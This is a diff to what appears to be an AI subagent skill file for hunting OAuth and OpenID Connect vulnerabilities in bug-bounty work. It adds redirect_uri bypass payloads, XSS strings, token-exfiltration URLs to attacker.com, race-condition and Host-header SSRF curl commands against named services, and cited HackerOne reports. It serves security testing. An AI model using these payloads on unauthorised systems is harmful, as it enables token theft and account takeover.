@@ -1,6 +1,6 @@
 ---
 name: hunt-oauth
-description: OAuth 2.0 / OpenID Connect hunter. Redirect URI bypass, state nonce leakage, CSRF on OAuth flow, token leakage via Referer, implicit flow weaknesses.
+description: OAuth 2.0 / OpenID Connect / OAuth 1.0a hunter. Redirect URI bypass (prefix/suffix match, path traversal, pseudo-protocols javascript:/data:, IDN homograph, double-encoded hash), state/nonce CSRF, OAuth 1.0a state-less login CSRF (oauth_token/oauth_verifier replay) and non-constant-time signature timing oracle, consent-screen CSRF and double-clickjacking, token leakage via Referer and landing-page sinks, race-condition token redemption (revocation bypass), bearer reuse on pooled connections (CVE-2022-22576 class), implicit flow weaknesses, token-exchange SSRF via Host header, crossdomain.xml token theft, signed-dashboard arbitrary-subdomain redirect, OAuth error-path debug-page disclosure, mobile logcat/deep-link leaks.
 sources: github, hackerone_public
 mode: subagent
 permission:
@@ -68,15 +68,37 @@ OAuth vulnerabilities are among the highest-value bug classes in web security be
 /auth?return_to=
 /oauth/redirect
 /push_notification_webview
+/oauth2/fallbacks/error                      ← OAuth error page (reflected-XSS sink)
+/oauth/shielder/mobile_login?redirect_to=    ← mobile "back to app" page (reflected-XSS sink)
+```
+
+### OAuth 1.0a URL Patterns (state-less dialect)
+```
+/auth/login/<provider>?oauth_token=...&oauth_verifier=...   ← login CSRF by token replay
+/oauth/request_token?oauth_callback=                        ← callback param reflected on authorize page (XSS sink)
+/oauth/authenticate?oauth_token=                            ← authorize step, token not session-bound
+?requestTokenAndRedirect=https://attacker.com              ← composite param appends oauth_token+verifier to bounce
 ```
 
 ### Response Headers That Signal OAuth
 ```
 Location: https://accounts.example.com/oauth/...
 Set-Cookie: oauth_state=
+Set-Cookie: oauth_redirect_uri=          ← redirect_uri carried in a COOKIE (Greenhouse)
 WWW-Authenticate: Bearer
 Content-Type: application/json (with access_token in body)
 ```
+
+### Flash crossdomain.xml Signals (legacy token-theft surface)
+```
+/oauth/crossdomain.xml                    ← allow-access-from="*" or overly-broad whitelist
+/crossdomain.xml                          ← e.g. *.yahoo.com / *.yimg.com (WordPress.com)
+```
+Flash policy files apply to their directory AND child dirs — a permissive `/oauth/crossdomain.xml` lets any domain Flash-load the authorize endpoint and read tokens cross-origin. `Security.loadPolicyFile(".../crossdomain.xml")` preloads a child-dir policy before requesting the URL, defeating directory inheritance. Grep OAuth/API hosts for `crossdomain.xml` / `clientaccesspolicy.xml` and enumerate whitelisted domains for SWF gadgets (cross-site flashing).
+
+### Mobile Leak Channels
+- **logcat**: any Android app can read `logcat` — grep for `code=`, `access_token`, OAuth response codes (`adb logcat -s <App>`, `logcat | grep -i oauth`). Pair with a hardcoded `client_secret` in the APK → derive access_token.
+- **Missing SSL pinning**: OAuth clients that skip certificate validation are MITM-able via rogue AP + transparent proxy (`iptables ... --dport 443 -j DNAT --to $BURP:8080`) — intercept the bearer/oauth traffic with an untrusted cert and check if the app still sends tokens.
 
 ### JavaScript Patterns (grep in JS bundles)
 ```javascript
@@ -98,6 +120,9 @@ intent://
 - Apps using Doorkeeper, OmniAuth, Devise (Ruby), Passport.js (Node), Spring Security OAuth
 - Social login buttons (Google, Facebook, Apple) = OAuth surface guaranteed
 - `.well-known/openid-configuration` present = full OIDC surface available
+- **OAuth 1.0a stacks**: Phabricator, Twitter login (pre-2.0), Fabric/Digits, respond.ly — NO `state` param exists; callback/verifier params are the CSRF surface
+- **Consent/authorize step** that POSTs (`POST /oauthAuthorize`) — test for missing Origin/CSRF token (consent-step CSRF) and double-clickjacking on the Authorize button
+- **Token-exchange endpoints that reconstruct their token URL from the `Host` header** (GitLab Jira `/oauth/access_token`) — blind SSRF surface
 
 ---
 
@@ -110,6 +135,14 @@ Before testing, identify which OAuth flow the target uses:
 - **Hybrid Flow**: Returns both a code and a token in the same response.
 
 To identify: intercept the initial `/authorize` request and check `response_type`. If it says `code`, it's authorization code flow. If it says `token` or `id_token`, it's implicit flow. Hybrid flows use `response_type=code%20token`.
+
+### OAuth 1.0a (state-less) Flow
+OAuth 1.0a has **no `state` parameter** — this is the defining security difference. The CSRF/account-linking primitive is the `oauth_token`/`oauth_verifier` pair itself:
+- `oauth_token` — the request token; NOT bound to the browser session that initiated it (can be reused cross-browser/session)
+- `oauth_verifier` — returned by the IdP after the user authorizes; exchanged for access
+- `oauth_callback` — where the user is returned post-authorization; often reflected unsanitized on the redirect page (XSS sink)
+
+Attack shape: attacker completes their own request-token flow, captures `oauth_token`+`oauth_verifier`, and sends the victim `/auth/login/<provider>?oauth_token=ATT&oauth_verifier=ATT` → victim's session links to the attacker's identity (login CSRF). Detection: does the authorize step bind the request token to the initiating session? Is there any CSRF value bound into `oauth_callback`?
 
 ---
 
@@ -158,7 +191,31 @@ To identify: intercept the initial `/authorize` request and check `response_type
    - Check if `client_secret` appears in JS bundles or APK resources
    - Test if token endpoint accepts arbitrary `redirect_uri` values when combined with leaked `client_id`/`client_secret`
 
-10. **Verify and document**
+10. **Test OAuth 1.0a (state-less) login CSRF**
+    - Replay a captured `oauth_token`+`oauth_verifier` pair in a victim's browser session
+    - Capture `oauth_callback` on `/oauth/request_token`; check if it's reflected unsanitized on the post-auth redirect page (XSS sink: `oauth_callback=javascript%3A%2F%2F"><script>alert(document.domain)</script>`)
+    - Test composite params like `requestTokenAndRedirect=` — validated only as a host whitelist but appends `oauth_token`+`oauth_verifier` to the bounce
+
+11. **Test consent/authorize-step CSRF** (not just the callback)
+    - Cross-site POST to the authorize/consent endpoint (`POST /oauthAuthorize`) with no Origin/CSRF token — can an attacker force a logged-in victim to approve the attacker's 3rd-party app?
+    - Test double-clickjacking on the Authorize button (align attacker's "Double Click" button over it in a new tab; first click closes attacker tab, second hits Authorize) — bypasses X-Frame-Options since it's not iframe-based
+
+12. **Test token-exchange race conditions**
+    - Fire N concurrent exchanges of the SAME authorization code (`grant_type=authorization_code`) — if 1..N distinct token pairs are issued, single-use is not atomic → after `/oauth/revoke` or settings revocation only ONE pair dies → **revocation bypass**
+    - Same primitive on `grant_type=refresh_token` (grows pairs exponentially)
+    - Verification: after revoke, iterate `GET /api/me?access_token=...` per token — any survivor = vulnerable
+
+13. **Test token-exchange SSRF via Host header**
+    - Repeat every OAuth callback/exchange POST with `Host:` pointed at a collab-collector listener. If the token URL is derived from `Host`, you get blind SSRF (GitLab Jira: `curl -X POST -H 'Host: 162.243.147.21:81' https://gitlab.com/-/jira/login/oauth/access_token`)
+
+14. **Test OAuth error/fallback pages as XSS sinks**
+    - Fuzz `/oauth2/fallbacks/error?error=&error_description=&error_hint=` and mobile `?redirect_to=` params for unsanitized reflection (error pages are attacker-input mirrors)
+
+15. **Test email-verification gate bypass variants**
+    - GET-vs-POST: is the IdP email-verify interstitial enforced only on the GET authorize page, not the POST handler? Replay the POST with a leaked CSRF token → code issued for an unverified-email account
+    - Pre-registration ATO: can an attacker sign up with the victim's UNVERIFIED email, then the victim's later OAuth login claims the pre-created account (bypassing verification)? Detection: does OAuth login enforce completed email verification and notify the owner that a password-holder exists?
+
+16. **Verify and document**
     - Confirm state is not validated → CSRF to account link
     - Confirm token lands on attacker domain → session theft
     - Confirm email verification skippable → auth bypass
@@ -252,6 +309,122 @@ grep -r "intent://\|deeplink\|scheme://" .
 curl https://target.com/.well-known/openid-configuration | python3 -m json.tool
 ```
 
+### Pseudo-protocol redirect_uri (XSS via HTML redirect page)
+Validator only checks for the PRESENCE of `://`, not the protocol → `javascript:` / `data:` pass:
+```
+https://login.uber.com/oauth/authorize?client_id=APP&response_type=code&scope=profile&redirect_uri=javascript:%2F%2Fgoog.com%2F%250Aalert(document.domain)%3B%2F%2F
+```
+Server emits an HTML meta-refresh page with `<a href="javascript://goog.com/%0Aalert(document.domain);//?error=access_denied#_">` → XSS in browsers with 302 disabled (Opera Mini, old Firefox) when the "Object Moved" link is clicked. `data:` URIs execute on Firefox.
+
+### OAuth 1.0a callback-locking bypass (path-only traversal)
+If the validator rejects `http/https/ftp` but allows relative paths (callback assumed to be a COMPLETE URI):
+```
+callback_url=a/../../login?redirect_after_login=https://cards.twitter.com/card_id
+# a/../home is a VALID path — traversal passes the protocol check
+```
+
+### Fragment token carriage through an open redirector
+Keep the token out of the redirector's query handling — it lands on the attacker host as a fragment:
+```
+/redirect?url=http://attacker.com#&oauth_token=...
+```
+
+### Double-encoded hash `%2523` → token into location.hash
+Append a double-encoded hash to a whitelisted-subdomain open redirect so the code/token is delivered as a real `#`:
+```
+https://cards.twitter.com/cards/18ce53y6aap/yyms%2523   → %2523 → %23 → #<stolen_access_token>
+```
+Read via `location.hash` on the attacker page.
+
+### OAuth 1.0a login CSRF (no state exists)
+```
+/auth/login/twitter:twitter.com/?oauth_token=ATTACKER_TOKEN&oauth_verifier=ATTACKER_VERIFIER
+# → "Victim is now logged in as attacker"
+# Fix pattern: bind a CSRF value as an extra parameter inside oauth_callback
+```
+
+### requestTokenAndRedirect composite-param token theft
+```
+https://app.respond.ly/_oauth/twitter/?requestTokenAndRedirect=https://hackerone.com
+# validated only as a host whitelist, but appends oauth_token + oauth_verifier to the bounce
+```
+
+### oauth_callback reflected-XSS (OAuth 1.0a)
+```
+https://api.twitter.com/oauth/request_token  with oauth_callback=javascript%3A%2F%2F"><script>alert(document.domain)</script>
+# reflected unsanitized on the post-authorization redirect page → attribute breakout
+```
+
+### OAuth error-page reflected XSS
+```
+https://auth2.zomato.com/oauth2/fallbacks/error?error=xss&error_description=xss&error_hint=xss
+# and mobile: /oauth/shielder/mobile_login?redirect_to=%22%3E%3Cimg%20src=%22%22%20onerror=%22alert(1)%22%3E
+# JS unicode-escape dialect to defeat literal matching:
+<marquee loop%3d1 width%3d0 onfinish%3dco\u006efirm(document.cookie)>XSS<%2fmarquee>
+```
+
+### Token-exchange race (revocation bypass)
+```bash
+# Fire N concurrent exchanges of the SAME code
+for i in $(seq 1 20); do
+  curl --data "grant_type=authorization_code&code=CODE&client_id=APP&client_secret=SECRET&redirect_uri=CB" "https://TARGET/oauth/token" &
+done
+# Same for refresh_token. Each success yields a fresh refresh_token (exponential growth).
+# After /oauth/revoke, test every token — survivors = revocation bypass.
+for t in $(cat tokens.txt); do curl -s "https://TARGET/api/me?access_token=$t"; done
+```
+
+### Token-exchange SSRF via Host header
+```bash
+curl -X POST -H 'Host: 162.243.147.21:81' 'https://target.com/-/jira/login/oauth/access_token'
+# GitLab reconstructs the token URL from Host → blind SSRF (allow_local_requests: true)
+```
+
+### Consent-screen scope misrepresentation test
+```bash
+# Cross-check consent-screen declared scopes vs scopes actually issued on the token
+# (Twitter leak: UI said "cannot read DMs" but DMs were readable — leaked official keys reused)
+curl -s -X POST https://target.com/oauth/token -d "grant_type=authorization_code&code=CODE&client_id=APP&client_secret=SECRET&redirect_uri=CB" | jq '.scope'
+```
+
+### OAuth1 signature comparison timing attack (non-constant-time oracle)
+If the server verifies OAuth 1.0a signatures with `==`/`===` (not `hash_equals`/`hmac.compare_digest`), the signature check leaks byte-by-byte via response-time differentials. Confirm the implementation first, then use a prefix-timed oracle:
+```bash
+# Measure per-byte response time to recover the expected signature
+# (Python: python-oauthlib / Stormpath comparisons were vulnerable to this)
+for prefix in 00 01 ... ff; do
+  curl -w '%{time_total}\n' -H "Authorization: OAuth realm=\"...\",oauth_signature=$prefix..." https://target/oauth/1.0/access_token
+done
+# Faster byte = correct guess. Full signature = forge any request.
+# Verify the comparator is constant-time before claiming: hash_equals() flattens timing.
+```
+
+### Bearer reuse on pooled connections (CVE-2022-22576 class)
+libcurl keeps keep-alive connections across requests; `Authorization: Bearer` set via `CURLOPT_HTTPAUTH`/`CURLOPT_USERPWD` is applied per-request unless the connection is reused — a pooled connection reuses the PREVIOUS user's bearer. Consequences: cross-user `Authorization: Bearer` swap on shared/keep-alive proxied OAuth backends; the client leaks user A's token to user B's request. Trigger by interleaving two authenticated sessions over one pooled connection:
+```bash
+# Session A (bearer A) then Session B (bearer B) back-to-back on same connection
+# → B's request may ride on A's bearer if the client doesn't force Connection: close
+curl --next -H "Authorization: Bearer TOKEN_A" https://target/api/me -H "Authorization: Bearer TOKEN_B" https://target/api/me
+# Test whether the client clears the connection between auth contexts (CURLOPT_FORBID_REUSE / Connection: close)
+```
+
+### Debug-page / show_exceptions disclosure on OAuth error paths
+Malformed `state`/`code` on an OAuth callback that runs with debug exceptions enabled dumps config/env/source paths:
+```bash
+# Greenhouse pattern: oauth_redirect_uri carried in a cookie + malformed code triggers show_exceptions
+curl -s -b "oauth_redirect_uri=https://app.greenhouse.io/..." "https://target/integrations/oauth/create?state=broken"
+# Hunt all callback endpoints for *_redirect_uri/state/code params in cookies AND query — both are sinks
+# Response with a full stack trace / source path = disclosure; chain to config/env leak
+```
+
+### Signed-dashboard-redirect arbitrary subdomain (Shopify pattern)
+The partners/vendor dashboard signs an OAuth redirect whose target subdomain is attacker-controlled:
+```
+https://partners.shopify.com/install_app?install_app[Select%20a%20store]=$$.myshopify.com
+# → a SIGNED OAuth redirect to the attacker's subdomain, carrying OAuth state/code
+```
+Attackers register the arbitrary store subdomain, receive the signed redirect, and harvest the OAuth exchange. Hunt: any dashboard flow where the "selected store/app" param is echoed into a signed `Location:`.
+
 ---
 
 ## Common Root Causes
@@ -271,6 +444,26 @@ curl https://target.com/.well-known/openid-configuration | python3 -m json.tool
 7. **Misconfigured OAuth application registration** — developers register wildcard redirect URIs (`https://*.example.com/*`) or don't restrict them at all during development and forget to lock down for production.
 
 8. **Client secrets embedded in mobile apps** — treating confidential client credentials as public, enabling an attacker with the secret to perform token requests with arbitrary redirect URIs.
+
+9. **OAuth 1.0a has no `state` parameter** — login CSRF is done by replaying an attacker's `oauth_token`/`oauth_verifier`; the request token is not bound to the initiating browser session (cross-session account linking).
+
+10. **Validator assumes `redirect_uri` is a COMPLETE URI** — path-only relative `callback_url` passes (`a/../home` is valid), and `://`-presence-only checks pass `javascript:`/`data:` pseudo-protocols (Uber, Periscope).
+
+11. **Consent/authorize step has no Origin/CSRF protection** — an attacker can cross-site-POST to force a logged-in victim to authorize the attacker's 3rd-party app, then capture the code (Periscope).
+
+12. **Authorization code / refresh token single-use is not enforced atomically** — concurrent redemption issues multiple token pairs; `/oauth/revoke` kills only one pair → revocation bypass.
+
+13. **OAuth token-exchange URL derived from the `Host` header** — overriding Host yields blind SSRF with `allow_local_requests: true` (GitLab Jira).
+
+14. **OAuth login path doesn't enforce completed email verification** — attacker pre-registers victim's unverified email; victim's later OAuth login claims the pre-created account (pre-ATO, Badoo/Reddit). Variant: email from the IdP claim not reserved as the account's canonical identifier → re-registration splits identity (Reddit).
+
+15. **Email-verify interstitial enforced on GET but not POST `/oauth/authorize`** — replaying the POST issues a code for an unverified-email account → cross-party ATO (LaravelShift/GitLab).
+
+16. **OAuth error/fallback pages reflect unsanitized params** — `/oauth2/fallbacks/error`, mobile `redirect_to`, and OAuth 1.0a `oauth_callback` are reflected-XSS sinks (Zomato, Mattermost, Twitter).
+
+17. **Permissive Flash `crossdomain.xml` sharing the OAuth authorize directory** — `allow-access-from="*"` + Flash directory-inheritance semantics → cross-origin token read (Vimeo, WordPress.com).
+
+18. **Consent screen misrepresents granted scope** — UI declares less than actually issued (Twitter DM leak via leaked official keys); **token logged to Android logcat** by SDKs readable by any installed app (Fabric, Coinbase); **OAuth client without SSL pinning** → MITM token theft (Twitter iOS).
 
 ---
 
@@ -402,6 +595,30 @@ redirect_uri=https://legit.com/logout?next=https://evil.com
 ### Implicit flow email binding
 **Bypass:** In implicit flow (`response_type=token`), after the redirect delivers the access token in the URL fragment, the callback page often makes a POST request with the token and user profile data (including email). Intercept this POST and change the `email` field to the victim's email before forwarding. If the server trusts the email from the POST body without re-validating against the token's identity claims, the session is created with the victim's email → ATO.
 
+### OAuth 1.0a — no state to bind
+**Bypass:** The request token itself is the CSRF primitive. Replay a captured `oauth_token`/`oauth_verifier` pair in the victim's browser to log them into the attacker's account. Countermeasure (documented in the Phabricator reports): bind a CSRF value as an extra parameter inside `oauth_callback`.
+
+### Token-reuse race for revocation bypass
+**Bypass:** Even with proper `state`, single-use enforcement of the authorization code is often non-atomic. Race the token endpoint (N concurrent exchanges of one code) → multiple valid token/refresh pairs → server-side revocation kills only one → attacker keeps a live pair.
+
+### Referrer-leak via landing-page path selection
+**Bypass:** Even with exact-match `redirect_uri` validation, if the registered URI is a whole domain (not a pinned path), pick a path that resolves to a page containing attacker-influenced or third-party outbound links (Fabric kit page, Crashlytics issue notes, user profile page, `/about`, `/metadata`). The code/token leaks via `Referer` when the outbound link fires. Detection nuance: some callback pages run JS that STRIPS `code` from the URL post-auth (a mitigation) — iterate paths to find pages where stripping does not occur.
+
+### Consent-screen double-clickjacking
+**Bypass:** X-Frame-Options / CSP `frame-ancestors` do NOT block this (not iframe-based). Attacker aligns a "Double Click" button over the OAuth Authorize button in a new tab; first click closes the attacker tab, second click lands on Authorize. Requires the victim to be logged in and an attacker pre-registered app.
+
+### Vanity/custom-domain page as redirect_uri sink
+**Bypass:** If a first-party page is mirrored/served under an attacker-chosen custom domain (Phabricator phame blog), use it as the `redirect_uri` — the host passes validation but content is attacker-reachable, capturing implicit-flow tokens.
+
+### Nested authorize-endpoint-as-redirector
+**Bypass:** Chain a first-party OAuth authorize endpoint as the `redirect_uri` of another IdP. The app's own authorize endpoint acts as an open redirect via its nested `redirect_uri` param (`%26`-encoded inner params). Bonus: an invalid/different `scope` makes the provider auto-redirect with no user interaction (one-click token theft).
+
+### Error-path redirect as open redirector
+**Bypass:** On an INVALID `scope`/`response_type`, the authorize endpoint still 302s to the supplied `redirect_uri` with an error query — turning any registered OAuth app into an open redirector/phishing launcher even when no token leaks. Trigger a server-side error during fuzzing and observe the redirect.
+
+### OAuth error page / callback param XSS
+**Bypass:** OAuth error fallback endpoints (`/oauth2/fallbacks/error` with `error`/`error_description`/`error_hint`), mobile "back to app" pages (`redirect_to`), and OAuth 1.0a `oauth_callback` reflect unsanitized → store/elevate via XSS. Use JS unicode-escape (`co\u006efirm`) inside on-event attributes to defeat literal string matching.
+
 ## Auth Helper
 
 For OAuth flows that require interactive login (social login, federated SSO), use:
@@ -438,71 +655,86 @@ A developer creates an account with an unverified email address. Normally the pl
 ### Scenario 3: OAuth Token Theft via Referrer Header on Language Change (Rockstar Games pattern)
 The OAuth callback page for Facebook login lands users at a URL containing the `access_token` in the query string. The page includes a language-switcher widget that makes a GET request to change locale preferences. This GET request includes the full page URL as a `Referer` header — containing the Facebook access token. An attacker who can read server logs (or who compromises the language-change endpoint, or who is a malicious advertiser with pixel access) harvests Facebook OAuth tokens from Referer logs. Result: the attacker can authenticate to the victim's Facebook account and any other service accepting that Facebook token, constituting a cross-platform account takeover. Business impact: GDPR/privacy violation, cross-service account compromise, potential regulatory liability.
 
+### Scenario 4: OAuth 1.0a Login CSRF → Victim Logged Into Attacker's Account (Phabricator/Twitter pattern)
+The platform uses OAuth 1.0a (no `state` parameter) for Twitter login. The attacker initiates a request-token flow with their own Twitter account, captures the `oauth_token` + `oauth_verifier` pair, then sends the victim a URL like `/auth/login/twitter:twitter.com/?oauth_token=ATT&oauth_verifier=ATT`. When the victim (who may have a cached session) clicks it, the application completes the login as the attacker's Twitter identity. Any actions the victim then takes — posting, linking accounts, entering payment data — land in the attacker's account. Impact: victim's activity/credentials captured under attacker control; combined with account-linking it becomes a permanent identity binding.
+
+### Scenario 5: Token-Exchange Race → Revocation Bypass (multi-provider pattern)
+The authorization code is single-use but the check is not atomic. The attacker fires 20 concurrent `grant_type=authorization_code` exchanges of the SAME captured code, and the server issues multiple distinct access-token/refresh-token pairs. The victim revokes access via `/oauth/revoke` or account settings, but only ONE pair is invalidated — the surviving pairs continue to work indefinitely. The same primitive on `grant_type=refresh_token` grows the pair count exponentially (each success mints a fresh refresh_token). Impact: persistent account access that defeats the user's and admin's revocation controls.
+
+### Scenario 6: Consent Double-Clickjacking → Silent App Authorization (WakaTime pattern)
+The OAuth consent page has proper `X-Frame-Options` and CSP `frame-ancestors`, so classic iframe clickjacking fails. The attacker instead opens the authorize URL in a new tab and overlays their own "Double Click" button. The victim's first click closes the attacker tab (via `window.close` on a popup the attacker opened), and the second click lands directly on the Authorize button. The attacker's pre-registered app (redirect_uri → `webhook.site` collector) receives the authorization code, and the attacker exchanges it for an access token with `read_orgs,write_orgs` scope — silently granting a malicious app full access to the victim's organizations.
+
 ---
 
-## Disclosed Report Citations (Backfill +9 — 2020-2024)
+## Disclosed Report Citations
 
-The following real, verified bug-bounty / coordinated-disclosure cases extend this skill beyond the original 10 internal references. Each is a distinct OAuth subclass with a working PoC documented in the cited writeup.
+The following real, verified bug-bounty / coordinated-disclosure cases extend this skill. Each is a distinct OAuth subclass with a working PoC documented in the cited report. `H1 #ID` only — the distilled methodology is what matters.
 
-11. **Semrush — IDN-homograph redirect_uri bypass** ([H1 #861940](https://hackerone.com/reports/861940))
-    - Subclass: `redirect_uri` bypass via Unicode-confusable host (homograph)
-    - Payload: `redirect_uri=https://oauth.šemrush.com/cb` (punycode `xn--emrush-9jb.com`) — passed Latin-only string check on validator
-    - Root cause: server validates `redirect_uri` host as ASCII-string equality but does not normalize Unicode → confusables → punycode before compare
-    - Disclosure: 2020, public bounty (amount not disclosed); discoverer Yassine Aboukir
+### OAuth 1.0a / Twitter-login dialect (state-less)
+1. **Periscope — OAuth 1.0a callback-locking bypass via path-only traversal + fragment token carriage** (H1 #110293)
+   - Payload: `callback_url=a/../../login?redirect_after_login=https://cards.twitter.com/card_id`; token carriage via `/redirect?url=http://attacker.com#&oauth_token=...`
+   - Root cause: callback-locking check assumes a COMPLETE URI — relative path-only `callback_url` passes the protocol check
+2. **Phabricator/Twitter — OAuth 1.0a login CSRF by token replay** (H1 #2228, H1 #13555)
+   - Payload: `/auth/login/twitter:twitter.com/?oauth_token=ATT&oauth_verifier=ATT` → victim logged into attacker account
+   - Root cause: OAuth 1.0a has no `state`; fix = bind a CSRF value as an extra parameter inside `oauth_callback`
+3. **Cross-browser request-token reuse** (H1 #46485) — OAuth 1.0a `oauth_token` not bound to the initiating session; authorize in browser B completes a flow started in browser A → account linking
+4. **Twitter — OAuth 1.0a `oauth_callback` reflected-XSS** (H1 #87040) — `oauth_callback=javascript%3A%2F%2F"><script>alert(document.domain)</script>` reflected unsanitized on the post-auth redirect page
+5. **respond.ly — `requestTokenAndRedirect` token+verifier leak** (H1 #7900) — composite param validated only as host whitelist but appends `oauth_token`+`oauth_verifier` to the bounce (H1 #9460 adds `//host` protocol-relative variation, blocked)
 
-12. **Bohemia Interactive — redirect_uri filter bypass (BiStudio)** ([H1 #405100](https://hackerone.com/reports/405100))
-    - Subclass: `redirect_uri` validation bypass → OAuth token exfiltration
-    - Payload: redirect_uri crafted to defeat the regex/prefix filter and land tokens on attacker host; reporter chained the bypass to a full token-leak PoC
-    - Root cause: weak redirect_uri filter that accepted attacker-controlled host while still matching the intended pattern
-    - Year: 2018-disclosed; remains a canonical example of regex-redirect_uri-bypass cited in subsequent reports
+### redirect_uri bypass variants
+6. **Semrush — IDN-homograph redirect_uri bypass** (H1 #861940) — `redirect_uri=https://oauth.šemrush.com/cb` (punycode `xn--emrush-9jb.com`) passed a Latin-only ASCII string check; confusables set includes sémrush/sêmrush/sèmrûsh/šemrush
+7. **Bohemia Interactive — redirect_uri startswith filter bypass** (H1 #405100) — `redirect_uri=http://xbox.dayz.comtest.com/api/auth/callback` defeats a `startsWith("https://xbox.dayz.com")` check
+8. **pixiv — path-traversal in OAuth redirect_uri → code leak via attacker's Google Analytics** (H1 #1861974) — `redirect_uri=.../../../../../ja/items/4503924` normalizes; attacker's own GA collects the unused code from `location.search`; also confirms `state` is unbound
+9. **Slack — OAuth2 redirect_uri domain-suffix bypass** (H1 #2559, H1 #2575) — `redirect_uri=https://www.givensite.com/../../redirect_url=https://www.evilsite.com/a.php%2Fcomplete` embeds a `redirect_url=` param into the traversed path; suffix-only host checks defeated by `slack.com.attacker.com`
+10. **Uber — pseudo-protocol redirect_uri XSS** (H1 #131052) — `redirect_uri=javascript:%2F%2Fgoog.com%2F%250Aalert(document.domain)%3B%2F%2F` passes a `://`-presence-only check → XSS via the HTML meta-refresh redirect page
+11. **Twitter/Microsoft — double-encoded hash `%2523` → token in location.hash** (H1 #131202) — append `%2523` to a whitelisted-subdomain open redirect so `%2523→%23→#` delivers the stolen access_token into `location.hash`
 
-13. **pixiv — path-traversal in OAuth `redirect_uri`** ([H1 #1861974](https://hackerone.com/reports/1861974))
-    - Subclass: path-traversal `redirect_uri` bypass → authorization-code leakage
-    - Payload: `redirect_uri=https://legit.pixiv.host/legit/../../attacker/cb` — server normalized after validation
-    - Root cause: validator inspected raw string; downstream HTTP/browser handled `../` traversal and emitted code to attacker path
-    - Disclosure: 2023, **$2,000 bounty**, 244 upvotes — confirmed paid
+### Referrer / landing-page token leak
+12. **GitHub — code leak via redirect_uri path selection + code-stripping bypass** (H1 #292783) — GitHub `login?return_to=` wrapper carries the full authorize URL; landing pages `/about`, `/metadata` with outbound links leak code in Referer; some pages' JS strips `code` (mitigation) — iterate to find non-stripping pages
+13. **Fabric/Digits — callback_url any-path landing + Referer leak** (H1 #166942) — `host=` + `callback_url=` (host-only check); land victim on a Crashlytics issue page with attacker-controlled NOTES link → token leaks via Referer on outbound click
+14. **Gratipay — profile page as redirect_uri + 3rd-party image Referer leak** (H1 #140432) — `redirect_uri=https://gratipay.com/~attacka/` lands code on a UGC page whose third-party image imports (ls.googleusercontent.com) amplify token leak
 
-14. **Slack — OAuth2 redirect_uri bypass (domain-suffix)** ([H1 #2575](https://hackerone.com/reports/2575))
-    - Subclass: `redirect_uri` validation bypass via domain-suffix / subdomain confusion
-    - Payload: redirect_uri using a domain that suffix-matched the registered host (e.g., `slack.com.attacker.com`) defeated the suffix-only check
-    - Root cause: `endsWith()` / suffix-match instead of strict host equality
-    - Disclosure: 2013 (foundational case still cited in modern OAuth training material) — Slack public bounty
+### Consent / authorize-step attacks
+15. **Periscope — consent-step CSRF** (H1 #215381) — `POST /oauthAuthorize` with no CSRF token or Origin validation; attacker forces victim to authorize attacker's app; also accepts `?abc` appended to redirect_uri
+16. **WakaTime — consent double-clickjacking** (H1 #3287060) — align a "Double Click" button over the Authorize button in a new tab; bypasses X-Frame-Options (not iframe-based)
+17. **Twitter — consent-screen scope misrepresentation** (H1 #434763) — UI says "cannot read DMs" but granted scope allows DM reads; aided by leaked official consumer keys reused by 3rd-party apps
+18. **Shopify Partners — `install_app[Select a store]` arbitrary store subdomain** (H1 #405697) — attacker-controlled `$$.myshopify.com` gets a SIGNED OAuth redirect from the partners dashboard
 
-15. **Booking.com (Facebook social-login)** ([Salt Labs writeup](https://salt.security/blog/traveling-with-oauth-account-takeover-on-booking-com))
-    - Subclass: three-step chain — open-redirect on whitelisted domain + redirect_uri bypass + `response_type` swap → Facebook OAuth code/token theft → ATO
-    - Payload: authorize URL with `redirect_uri=https://account.booking.com/<open-redirect>?next=https://attacker.tld/cb` and `response_type` toggled to leak tokens via fragment
-    - Root cause: validator trusted any path under `account.booking.com`; open redirect on that host bounced the auth code to attacker
-    - Disclosure: March 2023 — coordinated disclosure, no public bounty figure (~500M MAU exposure)
+### Token endpoint / exchange
+19. **GitLab Jira — token-exchange SSRF via Host header** (H1 #398799) — `curl -X POST -H 'Host: 162.243.147.21:81' https://gitlab.com/-/jira/login/oauth/access_token`; `Gitlab::HTTP.post(oauth_token_url, ..., allow_local_requests: true)` rebuilds token URL from Host; unauthenticated
+20. **OAuth 2 token-exchange race → revocation bypass** (H1 #55140) — N concurrent exchanges of the same code issue 1..N distinct token pairs; `/oauth/revoke` kills one pair only; same primitive on `grant_type=refresh_token` grows pairs exponentially
+21. **Greenhouse — `oauth_redirect_uri` in cookie + debug exception disclosure** (H1 #315205) — redirect_uri carried in `Cookie: oauth_redirect_uri=`; malformed state/code on `/integrations/oauth/create` triggers a `show_exceptions` page leaking config/env/source
 
-16. **Expo.io (`expo-auth-session`) — CVE-2023-28131** ([Salt Labs writeup](https://salt.security/blog/a-new-oauth-vulnerability-that-may-impact-hundreds-of-online-services))
-    - Subclass: scope-creep / unvalidated `returnUrl` parameter → cross-app OAuth-code theft (impacts every consumer of expo-auth-session social login)
-    - Payload: attacker passes `returnUrl=https://attacker.tld` to the OAuth proxy → Expo blindly forwards Facebook/Google/Apple/Twitter code to attacker
-    - Root cause: framework-level OAuth proxy did not validate `returnUrl` host before forwarding the social-IdP callback
-    - Disclosure: May 2023; CVSS 9.6; fixed Feb 2023 hotfix + deprecated by Feb 26 2023
+### Email-verification bypass / pre-ATO
+22. **Badoo — pre-registration of victim's unverified email → OAuth login bypass** (H1 #1074047) — attacker signs up with victim's UNREGISTERED email; victim's later OAuth login claims the account, bypassing verification → attacker logs in with password
+23. **Reddit — OAuth signup→logout→login claims victim identity** (H1 #1212374) — same pre-ATO class: OAuth account creation doesn't enforce completed email verification or surface that a password-holder exists; fix = block OAuth entry when another account has the same email
+24. **accounts.reddit.com — OAuth email not reserved → re-registration ATO** (H1 #1815463) — after Google OAuth login, the IdP `email` claim is not bound as the account's canonical identifier; re-registering the same email creates a second account → identity confusion
+25. **LaravelShift/GitLab — email-verify gate enforced on GET but not POST /oauth/authorize** (H1 #922456) — replay the authorize POST with a leaked CSRF token issues a code for an unverified-email account
 
-17. **Microsoft Azure AD multi-tenant — "nOAuth"** ([Descope writeup](https://www.descope.com/blog/post/noauth))
-    - Subclass: cross-IdP account-takeover via unverified, mutable `email` claim ("Pass-The-Token" equivalent)
-    - Payload: attacker sets Azure AD admin profile `mail` attribute to victim's address → clicks "Log in with Microsoft" on relying party that keys users by email claim → instant ATO
-    - Root cause: Microsoft `email` claim is mutable + unverified; RPs treated it as primary identifier
